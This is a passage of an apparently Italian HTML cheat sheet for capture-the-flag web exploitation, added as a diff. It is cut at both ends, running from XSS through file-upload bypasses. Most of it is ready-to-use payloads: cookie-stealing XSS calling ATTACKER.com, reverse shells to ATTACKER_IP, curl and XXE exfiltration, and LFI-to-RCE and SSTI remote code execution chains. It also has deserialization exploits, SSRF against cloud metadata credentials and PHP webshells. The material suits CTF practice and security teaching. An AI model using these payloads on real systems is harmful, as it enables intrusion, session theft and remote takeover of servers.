+<span class="vuln">&lt;a href="javascript:alert(1)"&gt;click&lt;/a&gt;</span>
+<span class="vuln">&lt;iframe src="javascript:alert(1)"&gt;</span>
+
+<span class="cm">&lt;!-- ===== IN ATTRIBUTO ===== --&gt;</span>
+<span class="cm">&lt;!-- Se il tuo input finisce dentro un attributo: --&gt;</span>
+<span class="vuln">" onfocus=alert(1) autofocus x="</span>
+<span class="vuln">" onmouseover=alert(1) x="</span>
+<span class="vuln">'&gt;&lt;script&gt;alert(1)&lt;/script&gt;</span>
+
+<span class="cm">&lt;!-- ===== DENTRO TAG SCRIPT ===== --&gt;</span>
+<span class="cm">&lt;!-- Se il tuo input è dentro un &lt;script&gt;var x = 'INPUT'&lt;/script&gt; --&gt;</span>
+<span class="vuln">'; alert(1); //</span>
+<span class="vuln">';alert(1);//</span>
+<span class="vuln">&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;</span>
+
+<span class="cm">&lt;!-- ===== BYPASS FILTRI ===== --&gt;</span>
+<span class="vuln">&lt;ScRiPt&gt;alert(1)&lt;/ScRiPt&gt;</span>                     <span class="cm">&lt;!-- case mix --&gt;</span>
+<span class="vuln">&lt;scr&lt;script&gt;ipt&gt;alert(1)&lt;/script&gt;</span>                <span class="cm">&lt;!-- double tag --&gt;</span>
+<span class="vuln">&lt;img src=x onerror=alert&#40;1&#41;&gt;</span>                   <span class="cm">&lt;!-- HTML entities --&gt;</span>
+<span class="vuln">&lt;img src=x onerror=\u0061\u006cert(1)&gt;</span>          <span class="cm">&lt;!-- Unicode escape --&gt;</span>
+<span class="vuln">&lt;img src=x onerror=eval(atob('YWxlcnQoMSk='))&gt;</span> <span class="cm">&lt;!-- base64 --&gt;</span>
+<span class="vuln">&lt;img/src=x onerror=alert(1)&gt;</span>                    <span class="cm">&lt;!-- / instead of space --&gt;</span>
+<span class="vuln">&lt;svg/onload=alert(1)&gt;</span>
+
+<span class="cm">&lt;!-- ===== RUBARE COOKIES (Stored XSS) ===== --&gt;</span>
+<span class="vuln">&lt;script&gt;
+  fetch('https://ATTACKER.com/steal?c='+document.cookie)
+&lt;/script&gt;</span>
+
+<span class="vuln">&lt;script&gt;
+  new Image().src='https://ATTACKER.com/?c='+document.cookie;
+&lt;/script&gt;</span>
+
+<span class="cm">&lt;!-- ===== DOM XSS ===== --&gt;</span>
+<span class="cm">&lt;!-- Se il JS fa: document.getElementById('x').innerHTML = location.hash --&gt;</span>
+<span class="vuln">http://target.ctf/#&lt;img src=x onerror=alert(1)&gt;</span></pre>
+    </div>
+
+    <div class="card danger">
+        <div class="card-header">🚨 Edge Cases XSS</div>
+        <ul>
+            <li><strong>CSP (Content Security Policy)</strong> → controlla l'header <span class="il">Content-Security-Policy</span>. Se <span class="il">script-src 'unsafe-inline'</span> non c'è, gli inline script sono bloccati. Usa event handlers o cerca un dominio in whitelist.</li>
+            <li><strong>HttpOnly cookie</strong> → <span class="il">document.cookie</span> non li vede. Fai richieste AJAX dallo stesso dominio.</li>
+            <li><strong>Filtro su <span class="il">alert</span></strong> → usa <span class="il">confirm(1)</span>, <span class="il">prompt(1)</span>, <span class="il">print()</span></li>
+            <li><strong>Filtro su parentesi <span class="il">()</span></strong> → <span class="il">alert`1`</span> (template literals) o <span class="il">onerror=alert</span> (senza parentesi per img)</li>
+            <li><strong>Template engine escape</strong> → controlla se escape solo <span class="il">&lt; &gt;</span> ma non gli attributi, o se esiste <span class="il">{{{ raw }}}</span></li>
+        </ul>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 5 ==================== -->
+<section id="s5" class="section">
+    <h2 class="section-title">⌨️ 5. Command Injection (OS Injection)</h2>
+    <div class="vuln-header"><span class="severity sev-critical">CRITICAL</span></div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Command Injection Payloads</span><span class="badge badge-bash">Shell</span></div>
+        <pre><span class="cm"># ===== BASIC: concatenazione comandi =====</span>
+<span class="vuln">; ls</span>                    <span class="cm"># sequenziale</span>
+<span class="vuln">| ls</span>                    <span class="cm"># pipe</span>
+<span class="vuln">|| ls</span>                   <span class="cm"># OR (esegue se il primo fallisce)</span>
+<span class="vuln">&& ls</span>                   <span class="cm"># AND (esegue se il primo ha successo)</span>
+<span class="vuln">$(ls)</span>                   <span class="cm"># command substitution</span>
+<span class="vuln">`ls`</span>                    <span class="cm"># backtick substitution</span>
+<span class="vuln">%0als</span>                   <span class="cm"># newline (%0a = \n)</span>
+
+<span class="cm"># ===== LEGGERE FILE =====</span>
+<span class="vuln">; cat /etc/passwd</span>
+<span class="vuln">; cat /flag.txt</span>
+<span class="vuln">| cat /flag*</span>
+<span class="vuln">$(cat /flag.txt)</span>
+
+<span class="cm"># ===== ALTERNATIVA A cat (se filtrato) =====</span>
+<span class="vuln">; tac /flag.txt</span>         <span class="cm"># stampa al contrario</span>
+<span class="vuln">; head /flag.txt</span>
+<span class="vuln">; tail /flag.txt</span>
+<span class="vuln">; less /flag.txt</span>
+<span class="vuln">; nl /flag.txt</span>          <span class="cm"># con numeri di riga</span>
+<span class="vuln">; sort /flag.txt</span>
+<span class="vuln">; xxd /flag.txt</span>         <span class="cm"># hex dump</span>
+<span class="vuln">; base64 /flag.txt</span>      <span class="cm"># output base64</span>
+<span class="vuln">; dd if=/flag.txt</span>
+<span class="vuln">; rev /flag.txt | rev</span>
+<span class="vuln">; find / -name flag*</span>
+
+<span class="cm"># ===== BYPASS FILTRI =====</span>
+
+<span class="cm"># Spazi filtrati? Usa $IFS (Internal Field Separator)</span>
+<span class="vuln">;cat$IFS/flag.txt</span>
+<span class="vuln">;cat${IFS}/flag.txt</span>
+<span class="vuln">;{cat,/flag.txt}</span>       <span class="cm"># bash brace expansion</span>
+<span class="vuln">;cat<>/flag.txt</span>         <span class="cm"># redirection trick</span>
+
+<span class="cm"># Keyword "cat" filtrata?</span>
+<span class="vuln">;c'a't /flag.txt</span>       <span class="cm"># quote splitting</span>
+<span class="vuln">;c\at /flag.txt</span>        <span class="cm"># backslash</span>
+<span class="vuln">;c""at /flag.txt</span>       <span class="cm"># empty quotes</span>
+<span class="vuln">;/bin/c?t /flag.txt</span>    <span class="cm"># wildcard</span>
+<span class="vuln">;$(echo Y2F0)|sh</span>       <span class="cm"># base64: echo "cat" | base64 → Y2F0</span>
+
+<span class="cm"># Slash filtrata?</span>
+<span class="vuln">;cat ${HOME:0:1}flag.txt</span>   <span class="cm"># ${HOME:0:1} = "/"</span>
+
+<span class="cm"># ===== REVERSE SHELL =====</span>
+<span class="vuln">; bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1</span>
+<span class="vuln">; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("ATTACKER",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'</span>
+
+<span class="cm"># ===== WINDOWS =====</span>
+<span class="vuln">& dir</span>
+<span class="vuln">| type C:\flag.txt</span>
+<span class="vuln">& powershell -c "Get-Content C:\flag.txt"</span></pre>
+    </div>
+
+    <div class="card danger">
+        <div class="card-header">🚨 Edge Case: Blind Command Injection</div>
+        <p>Se non vedi l'output del comando:</p>
+        <ul>
+            <li><strong>Time-based</strong>: <span class="il">; sleep 10</span> — se la risposta tarda, c'è injection</li>
+            <li><strong>Out-of-band (DNS)</strong>: <span class="il">; nslookup $(whoami).ATTACKER.com</span></li>
+            <li><strong>File write</strong>: <span class="il">; cat /flag.txt > /var/www/html/out.txt</span> poi visita <span class="il">/out.txt</span></li>
+            <li><strong>curl/wget</strong>: <span class="il">; curl http://ATTACKER.com/$(cat /flag.txt | base64)</span></li>
+        </ul>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 6 ==================== -->
+<section id="s6" class="section">
+    <h2 class="section-title">📁 6. Path Traversal & LFI / RFI</h2>
+    <div class="vuln-header"><span class="severity sev-high">HIGH</span></div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Path Traversal / LFI Payloads</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># ===== PATH TRAVERSAL BASICO =====</span>
+<span class="vuln">http://target.ctf/page?file=../../../../etc/passwd</span>
+<span class="vuln">http://target.ctf/page?file=....//....//....//etc/passwd</span>    <span class="cm"># doppio ../</span>
+<span class="vuln">http://target.ctf/page?file=..%2f..%2f..%2f..%2fetc/passwd</span>  <span class="cm"># URL encode</span>
+<span class="vuln">http://target.ctf/page?file=%2e%2e%2f%2e%2e%2fetc/passwd</span>   <span class="cm"># full encode</span>
+<span class="vuln">http://target.ctf/page?file=..%252f..%252fetc/passwd</span>       <span class="cm"># double encode</span>
+<span class="vuln">http://target.ctf/page?file=....\/....\/etc/passwd</span>          <span class="cm"># backslash</span>
+
+<span class="cm"># ===== LFI — FILE INTERESSANTI LINUX =====</span>
+<span class="vuln">/etc/passwd</span>
+<span class="vuln">/etc/shadow</span>              <span class="cm"># richiede root</span>
+<span class="vuln">/proc/self/environ</span>       <span class="cm"># variabili d'ambiente</span>
+<span class="vuln">/proc/self/cmdline</span>       <span class="cm"># comando che ha avviato il processo</span>
+<span class="vuln">/var/log/apache2/access.log</span>  <span class="cm"># log poisoning!</span>
+<span class="vuln">/var/www/html/config.php</span>    <span class="cm"># credenziali DB</span>
+<span class="vuln">/var/www/html/.env</span>          <span class="cm"># secret keys</span>
+<span class="vuln">/home/user/.ssh/id_rsa</span>      <span class="cm"># chiave privata SSH</span>
+<span class="vuln">/home/user/.bash_history</span>    <span class="cm"># comandi passati</span>
+<span class="vuln">/flag.txt</span>
+<span class="vuln">/app/flag.txt</span>
+
+<span class="cm"># ===== LFI — FILE INTERESSANTI WINDOWS =====</span>
+<span class="vuln">C:\Windows\System32\drivers\etc\hosts</span>
+<span class="vuln">C:\Windows\win.ini</span>
+<span class="vuln">C:\inetpub\wwwroot\web.config</span>
+<span class="vuln">C:\Users\Administrator\Desktop\flag.txt</span>
+
+<span class="cm"># ===== PHP WRAPPERS (LFI → RCE!) =====</span>
+
+<span class="cm"># Leggi source code PHP (senza eseguirlo)</span>
+<span class="vuln">?file=php://filter/convert.base64-encode/resource=index.php</span>
+<span class="cm"># Output: base64 del source code → decodifica per leggere</span>
+
+<span class="cm"># RCE tramite data:// wrapper</span>
+<span class="vuln">?file=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg==&c=id</span>
+<span class="cm"># Il base64 decodifica a: &lt;?php system($_GET['c']); ?&gt;</span>
+
+<span class="cm"># RCE tramite php://input (se allow_url_include=On)</span>
+<span class="vuln">POST /?file=php://input</span>
+<span class="cm"># Body: &lt;?php system('cat /flag.txt'); ?&gt;</span>
+
+<span class="cm"># RCE tramite expect://</span>
+<span class="vuln">?file=expect://id</span>
+
+<span class="cm"># Log Poisoning (LFI → RCE)</span>
+<span class="cm"># Step 1: Inietta PHP nel User-Agent</span>
+<span class="prompt">$</span> curl http://target.ctf/ -H "User-Agent: &lt;?php system(\$_GET['c']); ?&gt;"
+<span class="cm"># Step 2: Includi il log file</span>
+<span class="vuln">?file=../../../../var/log/apache2/access.log&c=cat+/flag.txt</span>
+
+<span class="cm"># ===== RFI (Remote File Inclusion) =====</span>
+<span class="cm"># Richiede allow_url_include=On in php.ini</span>
+<span class="vuln">?file=http://ATTACKER.com/shell.php</span>
+<span class="vuln">?file=http://ATTACKER.com/shell.txt</span>   <span class="cm"># PHP lo esegue comunque</span></pre>
+    </div>
+
+    <div class="card warning">
+        <div class="card-header">⚠️ Edge Case: Null Byte & Estensione forzata</div>
+        <div class="code-block">
+            <div class="code-header"><span class="lang">Bypass</span></div>
+            <pre><span class="cm"># Se il server aggiunge ".php" al tuo input:</span>
+<span class="cm"># include($_GET['file'] . ".php");</span>
+
+<span class="cm"># PHP < 5.3: null byte truncation</span>
+<span class="vuln">?file=../../../../etc/passwd%00</span>
+<span class="cm"># Il %00 termina la stringa prima di .php</span>
+
+<span class="cm"># Trucco lungo path (PHP < 5.3)</span>
+<span class="vuln">?file=../../../../etc/passwd/./././././[...ripeti 4096 volte...]</span>
+
+<span class="cm"># php://filter funziona anche con estensione aggiunta:</span>
+<span class="vuln">?file=php://filter/convert.base64-encode/resource=config</span>
+<span class="cm"># Il server fa: include("php://filter/...resource=config.php")</span>
+<span class="cm"># E funziona! Legge config.php in base64</span></pre>
+        </div>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 7 ==================== -->
+<section id="s7" class="section">
+    <h2 class="section-title">🧩 7. Server-Side Template Injection (SSTI)</h2>
+    <div class="vuln-header"><span class="severity sev-critical">CRITICAL</span></div>
+
+    <h3>🔍 Detection — Qual è il template engine?</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">SSTI Detection Payloads</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># Inserisci questi in ogni campo input:</span>
+
+<span class="vuln">{{7*7}}</span>           <span class="cm">→ Se mostra "49" → Jinja2, Twig, o simile</span>
+<span class="vuln">${7*7}</span>            <span class="cm">→ Se mostra "49" → Freemarker, Mako, EL</span>
+<span class="vuln">#{7*7}</span>            <span class="cm">→ Se mostra "49" → Thymeleaf, Ruby ERB</span>
+<span class="vuln"><%= 7*7 %></span>        <span class="cm">→ Se mostra "49" → ERB (Ruby), EJS (Node)</span>
+<span class="vuln">{{7*'7'}}</span>         <span class="cm">→ Se mostra "7777777" → Jinja2 (Python)</span>
+                   <span class="cm">→ Se mostra "49" → Twig (PHP)</span>
+
+<span class="cm"># Albero decisionale:
+#   {{7*7}} = 49
+#     ├── {{7*'7'}} = "7777777" → Jinja2 (Python)
+#     ├── {{7*'7'}} = "49"      → Twig (PHP)
+#     └── {{7*'7'}} = errore    → altro
+#   ${7*7} = 49
+#     ├── ${T(java.lang.Runtime)} funziona → Spring/Java EL
+#     └── FreeMarker / Velocity
+#   <%= 7*7 %> = 49 → ERB / EJS</span></pre>
+    </div>
+
+    <h3>🎯 Exploitation per engine</h3>
+
+    <h4>Jinja2 (Python / Flask) <span class="edge-badge">MOLTO COMUNE CTF</span></h4>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Jinja2 SSTI → RCE</span><span class="badge badge-py">Python</span></div>
+        <pre><span class="cm"># Leggi config Flask (spesso contiene SECRET_KEY)</span>
+<span class="vuln">{{ config }}</span>
+<span class="vuln">{{ config.items() }}</span>
+<span class="vuln">{{ request.environ }}</span>
+
+<span class="cm"># RCE classico: risali la gerarchia di classi</span>
+<span class="vuln">{{ ''.__class__.__mro__[1].__subclasses__() }}</span>
+<span class="cm"># Cerca la classe subprocess.Popen o os._wrap_close</span>
+
+<span class="cm"># RCE diretto (trova l'indice giusto!)</span>
+<span class="vuln">{{ ''.__class__.__mro__[1].__subclasses__()[407]('cat /flag.txt', shell=True, stdout=-1).communicate()[0] }}</span>
+
+<span class="cm"># Versione più affidabile: cerca Popen per nome</span>
+<span class="vuln">{% for c in ''.__class__.__mro__[1].__subclasses__() %}
+  {% if 'Popen' in c.__name__ %}
+    {{ c('cat /flag.txt', shell=True, stdout=-1).communicate() }}
+  {% endif %}
+{% endfor %}</span>
+
+<span class="cm"># Alternativa con lipsum (Flask-specific)</span>
+<span class="vuln">{{ lipsum.__globals__['os'].popen('id').read() }}</span>
+<span class="vuln">{{ cycler.__init__.__globals__.os.popen('cat /flag.txt').read() }}</span>
+
+<span class="cm"># Se {{ }} sono filtrate, usa {% %}</span>
+<span class="vuln">{% print(config) %}</span>
+
+<span class="cm"># Se "class" è filtrato:</span>
+<span class="vuln">{{ ''['__cl'+'ass__'] }}</span>
+<span class="vuln">{{ ''|attr('__class__') }}</span>
+
+<span class="cm"># Se underscore è filtrato:</span>
+<span class="vuln">{{ ''|attr('\x5f\x5fclass\x5f\x5f') }}</span>
+<span class="vuln">{{ request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fbuiltins\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fimport\x5f\x5f')('os')|attr('popen')('id')|attr('read')() }}</span></pre>
+    </div>
+
+    <h4>Twig (PHP)</h4>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Twig SSTI</span><span class="badge badge-php">PHP</span></div>
+        <pre><span class="vuln">{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("cat /flag.txt")}}</span>
+
+<span class="cm"># Twig 3.x:</span>
+<span class="vuln">{{['cat /flag.txt']|filter('system')}}</span>
+<span class="vuln">{{['id']|filter('exec')}}</span></pre>
+    </div>
+
+    <h4>Node.js (EJS, Pug, Nunjucks)</h4>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Node.js SSTI</span><span class="badge badge-js">Node</span></div>
+        <pre><span class="cm"># Nunjucks</span>
+<span class="vuln">{{range.constructor("return global.process.mainModule.require('child_process').execSync('cat /flag.txt').toString()")()}}</span>
+
+<span class="cm"># Pug</span>
+<span class="vuln">- var x = global.process.mainModule.require('child_process').execSync('cat /flag.txt').toString()</span>
+<span class="vuln">= x</span></pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 8 ==================== -->
+<section id="s8" class="section">
+    <h2 class="section-title">📦 8. Insecure Deserialization</h2>
+    <div class="vuln-header"><span class="severity sev-critical">CRITICAL</span></div>
+
+    <h3>PHP Object Injection</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">PHP</span><span class="badge badge-php">PHP</span></div>
+        <pre><span class="cm"># Se il server fa: unserialize($_COOKIE['data'])</span>
+<span class="cm"># E c'è una classe con __destruct() o __wakeup() pericoloso:</span>
+
+<span class="cm"># Classe vulnerabile nel source code:</span>
+<span class="cm"># class FileReader {</span>
+<span class="cm">#     public $filename = "/dev/null";</span>
+<span class="cm">#     function __destruct() { echo file_get_contents($this->filename); }</span>
+<span class="cm"># }</span>
+
+<span class="cm"># Payload serializzato:</span>
+<span class="vuln">O:10:"FileReader":1:{s:8:"filename";s:10:"/flag.txt";}</span>
+
+<span class="cm"># Genera con PHP:</span>
+<span class="kw">&lt;?php</span>
+<span class="kw">class</span> <span class="fn">FileReader</span> { <span class="kw">public</span> <span class="var">$filename</span> = <span class="str">"/flag.txt"</span>; }
+<span class="fn">echo</span> <span class="fn">urlencode</span>(<span class="fn">serialize</span>(<span class="kw">new</span> <span class="fn">FileReader</span>()));
+<span class="cm">// O%3A10%3A%22FileReader%22%3A1%3A%7Bs%3A8%3A%22filename%22%3Bs%3A10%3A%22%2Fflag.txt%22%3B%7D</span></pre>
+    </div>
+
+    <h3>Python Pickle Deserialization</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Python Pickle RCE</span><span class="badge badge-py">Python</span></div>
+        <pre><span class="kw">import</span> pickle, base64, os
+
+<span class="kw">class</span> <span class="fn">Exploit</span>:
+    <span class="kw">def</span> <span class="fn">__reduce__</span>(<span class="var">self</span>):
+        <span class="kw">return</span> (os.system, (<span class="str">"cat /flag.txt"</span>,))
+
+<span class="var">payload</span> = base64.<span class="fn">b64encode</span>(pickle.<span class="fn">dumps</span>(<span class="fn">Exploit</span>()))
+<span class="fn">print</span>(<span class="var">payload</span>.<span class="fn">decode</span>())
+<span class="cm"># Invia come cookie o parametro dove il server fa pickle.loads()</span></pre>
+    </div>
+
+    <h3>Node.js / Java</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Node.js node-serialize</span><span class="badge badge-js">Node</span></div>
+        <pre><span class="cm"># Se il server usa: require('node-serialize').unserialize(input)</span>
+<span class="vuln">{"rce":"_$$ND_FUNC$$_function(){require('child_process').execSync('cat /flag.txt').toString()}()"}</span>
+
+<span class="cm"># Java: usa ysoserial per generare payload gadget chain</span>
+<span class="prompt">$</span> java -jar ysoserial.jar CommonsCollections1 "cat /flag.txt" | base64</pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 9 ==================== -->
+<section id="s9" class="section">
+    <h2 class="section-title">🔐 9. Authentication Bypass & Session</h2>
+    <div class="vuln-header"><span class="severity sev-high">HIGH</span></div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Auth Bypass Techniques</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># ===== SQL INJECTION NEL LOGIN =====</span>
+Username: <span class="vuln">admin' -- -</span>
+Password: <span class="vuln">qualsiasi</span>
+
+Username: <span class="vuln">' OR 1=1 -- -</span>
+Username: <span class="vuln">admin'/*</span>
+Username: <span class="vuln">' OR 1=1 LIMIT 1-- -</span>
+
+<span class="cm"># ===== DEFAULT CREDENTIALS =====</span>
+admin:admin
+admin:password
+admin:admin123
+root:toor
+test:test
+guest:guest
+
+<span class="cm"># ===== TYPE JUGGLING (PHP) =====</span>
+<span class="cm"># PHP: "0e123" == "0e456" è TRUE! (entrambi == 0 in confronto loose)</span>
+<span class="cm"># Se il server fa: if ($_POST['password'] == $hash)</span>
+<span class="cm"># E l'hash inizia con "0e" seguito da soli numeri:</span>
+Password: <span class="vuln">0</span>      <span class="cm"># 0 == "0eXXX" è TRUE in PHP</span>
+
+<span class="cm"># Magic hashes MD5 che iniziano con 0e:</span>
+<span class="cm"># md5("240610708")  = "0e462097431906509019562988736854"</span>
+<span class="cm"># md5("QNKCDZO")    = "0e830400451993494058024219903391"</span>
+Password: <span class="vuln">240610708</span>
+
+<span class="cm"># Array bypass (PHP):</span>
+<span class="cm"># strcmp([], "password") restituisce NULL, che == 0 → TRUE</span>
+<span class="vuln">POST: password[]=</span>
+
+<span class="cm"># ===== FORZA BRUTA SU PARAMETRI =====</span>
+<span class="cm"># Modifica il parametro role/admin/is_admin nel cookie o body</span>
+<span class="vuln">Cookie: role=admin</span>
+<span class="vuln">POST: {"username":"user","role":"admin"}</span>
+<span class="vuln">POST: {"username":"user","is_admin":true}</span>
+
+<span class="cm"># ===== IDOR (cambia ID) =====</span>
+<span class="vuln">/api/user/1</span>       <span class="cm"># tuo profilo</span>
+<span class="vuln">/api/user/0</span>       <span class="cm"># admin?</span>
+<span class="vuln">/api/user/2</span>       <span class="cm"># altro utente?</span>
+
+<span class="cm"># ===== HEADER BYPASS =====</span>
+<span class="vuln">X-Forwarded-For: 127.0.0.1</span>
+<span class="vuln">X-Real-IP: 127.0.0.1</span>
+<span class="vuln">X-Custom-IP-Authorization: 127.0.0.1</span>
+<span class="vuln">X-Originating-IP: 127.0.0.1</span>
+
+<span class="cm"># ===== HTTP VERB TAMPERING =====</span>
+<span class="cm"># Se GET /admin è bloccato, prova:</span>
+<span class="prompt">$</span> curl -X POST http://target.ctf/admin
+<span class="prompt">$</span> curl -X PUT http://target.ctf/admin
+<span class="prompt">$</span> curl -X PATCH http://target.ctf/admin</pre>
+    </div>
+
+    <div class="card danger">
+        <div class="card-header">🚨 Edge Case: PHP Type Juggling dettagliato</div>
+        <div class="code-block">
+            <div class="code-header"><span class="lang">PHP comparazioni loose (==)</span><span class="badge badge-php">PHP</span></div>
+            <pre><span class="cm">// Queste sono TUTTE TRUE in PHP con ==</span>
+<span class="str">"0"</span>  == <span class="num">false</span>        <span class="cm">// TRUE</span>
+<span class="str">""</span>   == <span class="num">false</span>        <span class="cm">// TRUE</span>
+<span class="str">"0"</span>  == <span class="num">NULL</span>         <span class="cm">// FALSE (in PHP 8: TRUE cambia!)</span>
+<span class="str">""</span>   == <span class="num">NULL</span>         <span class="cm">// TRUE</span>
+<span class="num">0</span>    == <span class="str">"abc"</span>        <span class="cm">// TRUE in PHP 7! (PHP 8: FALSE)</span>
+<span class="str">"0e123"</span> == <span class="str">"0e456"</span>  <span class="cm">// TRUE (entrambi = 0 come float)</span>
+<span class="str">"1"</span>  == <span class="num">true</span>         <span class="cm">// TRUE</span>
+[] == <span class="num">false</span>          <span class="cm">// TRUE</span>
+
+<span class="cm">// SOLUZIONE: usa === (confronto stretto)</span></pre>
+        </div>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 10 ==================== -->
+<section id="s10" class="section">
+    <h2 class="section-title">🌐 10. SSRF & XXE</h2>
+
+    <h3>🔄 SSRF (Server-Side Request Forgery) <span class="severity sev-high">HIGH</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">SSRF Payloads</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># Se il server prende un URL e lo fetcha:</span>
+<span class="cm"># http://target.ctf/fetch?url=USER_INPUT</span>
+
+<span class="cm"># ===== Accesso a servizi interni =====</span>
+<span class="vuln">url=http://127.0.0.1/admin</span>
+<span class="vuln">url=http://localhost/admin</span>
+<span class="vuln">url=http://0.0.0.0/admin</span>
+<span class="vuln">url=http://[::1]/admin</span>                 <span class="cm"># IPv6 localhost</span>
+<span class="vuln">url=http://0x7f000001/admin</span>             <span class="cm"># hex IP</span>
+<span class="vuln">url=http://2130706433/admin</span>             <span class="cm"># decimal IP</span>
+<span class="vuln">url=http://0177.0.0.1/admin</span>             <span class="cm"># octal IP</span>
+<span class="vuln">url=http://127.0.0.1:8080/flag</span>          <span class="cm"># altra porta</span>
+<span class="vuln">url=http://internal-service:3000/api/flag</span>
+
+<span class="cm"># ===== Cloud metadata (AWS, GCP, Azure) =====</span>
+<span class="vuln">url=http://169.254.169.254/latest/meta-data/</span>
+<span class="vuln">url=http://169.254.169.254/latest/meta-data/iam/security-credentials/</span>
+<span class="vuln">url=http://metadata.google.internal/computeMetadata/v1/</span>
+
+<span class="cm"># ===== File protocol =====</span>
+<span class="vuln">url=file:///etc/passwd</span>
+<span class="vuln">url=file:///flag.txt</span>
+<span class="vuln">url=file:///proc/self/environ</span>
+
+<span class="cm"># ===== Bypass filtri su "localhost" =====</span>
+<span class="vuln">url=http://127.1/admin</span>
+<span class="vuln">url=http://0/admin</span>
+<span class="vuln">url=http://localtest.me/admin</span>           <span class="cm"># DNS che risolve a 127.0.0.1</span>
+<span class="vuln">url=http://spoofed.burpcollaborator.net</span> <span class="cm"># DNS rebinding</span>
+<span class="vuln">url=http://customer.ctf@127.0.0.1/admin</span> <span class="cm"># @ trick</span></pre>
+    </div>
+
+    <h3>📄 XXE (XML External Entity) <span class="severity sev-high">HIGH</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">XXE Payloads</span><span class="badge badge-html">XML</span></div>
+        <pre><span class="cm">&lt;!-- ===== FILE READ ===== --&gt;</span>
+<span class="vuln">&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;
+]&gt;
+&lt;data&gt;&amp;xxe;&lt;/data&gt;</span>
+
+<span class="cm">&lt;!-- ===== FILE READ con flag ===== --&gt;</span>
+<span class="vuln">&lt;?xml version="1.0"?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM "file:///flag.txt"&gt;
+]&gt;
+&lt;user&gt;&lt;name&gt;&amp;xxe;&lt;/name&gt;&lt;/user&gt;</span>
+
+<span class="cm">&lt;!-- ===== PHP wrapper per file con caratteri speciali ===== --&gt;</span>
+<span class="vuln">&lt;!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/flag.txt"&gt;</span>
+
+<span class="cm">&lt;!-- ===== SSRF via XXE ===== --&gt;</span>
+<span class="vuln">&lt;!ENTITY xxe SYSTEM "http://internal-server/secret"&gt;</span>
+
+<span class="cm">&lt;!-- ===== Blind XXE (out-of-band) ===== --&gt;</span>
+<span class="vuln">&lt;!ENTITY % dtd SYSTEM "http://ATTACKER.com/evil.dtd"&gt;
+%dtd;</span>
+
+<span class="cm">&lt;!-- evil.dtd sul tuo server: --&gt;</span>
+<span class="cm">&lt;!ENTITY % file SYSTEM "file:///flag.txt"&gt;</span>
+<span class="cm">&lt;!ENTITY % eval "&lt;!ENTITY &amp;#x25; exfil SYSTEM 'http://ATTACKER.com/?data=%file;'&gt;"&gt;</span>
+<span class="cm">%eval;%exfil;</span></pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 11 ==================== -->
+<section id="s11" class="section">
+    <h2 class="section-title">📤 11. File Upload Vulnerabilities</h2>
+    <div class="vuln-header"><span class="severity sev-critical">CRITICAL</span></div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">File Upload Bypass</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># ===== WEBSHELL PHP MINIMA =====</span>
+<span class="cm"># Salvala come shell.php:</span>
+<span class="vuln">&lt;?php system($_GET['c']); ?&gt;</span>
+<span class="cm"># Uso: http://target.ctf/uploads/shell.php?c=cat+/flag.txt</span>
+
+<span class="cm"># One-liner ancora più corto:</span>
+<span class="vuln">&lt;?=`$_GET[c]`?&gt;</span>
+
+<span class="cm"># ===== BYPASS FILTRI ESTENSIONE =====</span>
+<span class="vuln">shell.php</span>          <span class="cm"># bloccato</span>
+<span class="vuln">shell.php5</span>         <span class="cm"># alternativa PHP</span>
+<span class="vuln">shell.phtml</span>
+<span class="vuln">shell.phar</span>
+<span class="vuln">shell.phps</span>
+<span class="vuln">shell.pHp</span>          <span class="cm"># case sensitivity</span>
+<span class="vuln">shell.php.jpg</span>      <span class="cm"># doppia estensione (Apache)</span>
+<span class="vuln">shell.php%00.jpg</span>   <span class="cm"># null byte (vecchi PHP)</span>
+<span class="vuln">shell.php;.jpg</span>     <span class="cm"># punto e virgola</span>
+<span class="vuln">shell.jpg.php</span>
+<span class="vuln">.htaccess</span>          <span class="cm"># inietta: AddType application/x-httpd-php .jpg</span>
+
+<span class="cm"># ===== BYPASS CONTENT-TYPE =====</span>
+<span class="cm"># Modifica in Burp il Content-Type:</span>
+<span class="vuln">Content-Type: image/jpeg</span>      <span class="cm"># anche se è PHP!</span>
+<span class="vuln">Content-Type: image/png</span>
+
+<span class="cm"># ===== BYPASS MAGIC BYTES =====</span>
